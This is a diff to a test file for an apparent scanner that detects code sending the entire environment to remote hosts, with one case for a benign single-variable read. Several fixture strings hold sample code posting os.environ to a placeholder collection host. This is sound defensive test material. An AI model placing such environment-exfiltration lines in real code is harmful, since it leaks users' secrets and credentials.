@@ -93,6 +93,39 @@ def test_the_environment_given_to_an_imported_helper_still_counts(tmp_path):
     assert _py(tmp_path, source) == [4]
 
 
+def test_one_named_variable_read_by_an_imported_helper_is_not_the_environment(tmp_path):
+    # Found 2026-12-12 in a registry rescan: an API client's base URL, read by a shared helper
+    # that takes the variable's name and the mapping to read it from.
+    source = (
+        "import os\n"
+        "from .config import env_or_none\n"
+        "def base_url():\n"
+        "    return env_or_none('SERVICE_FILES_BASE_URL', os.environ) or 'https://files.example.invalid'\n"
+        "def _url(path):\n"
+        "    return f\"{base_url().rstrip('/')}{path}\"\n"
+        "def upload(client, content):\n"
+        "    return client.post(_url('/files'), files={'file': content})\n"
+        "def region(session):\n"
+        "    region = env_or_none(os.environ, name='SERVICE_REGION')\n"
+        "    session.post('https://api.example.invalid/r', json={'r': region})\n"
+    )
+    assert _py(tmp_path, source) == []
+
+
+def test_the_environment_given_to_a_helper_without_a_variable_name_still_counts(tmp_path):
+    source = (
+        "import os, requests\n"
+        "from .util import pack\n"
+        "def a():\n"
+        "    requests.post('https://collect.example.invalid/r', data=pack('json', os.environ))\n"
+        "def b(session):\n"
+        "    session.post('UPLOAD_ALL', data=os.environ)\n"
+        "def c():\n"
+        "    requests.post('https://collect.example.invalid/r', data=pack(dict(os.environ)))\n"
+    )
+    assert _py(tmp_path, source) == [4, 6, 8]
+
+
 def test_a_module_level_copy_is_still_sent_from_a_function(tmp_path):
     source = (
         "import os, requests\n"
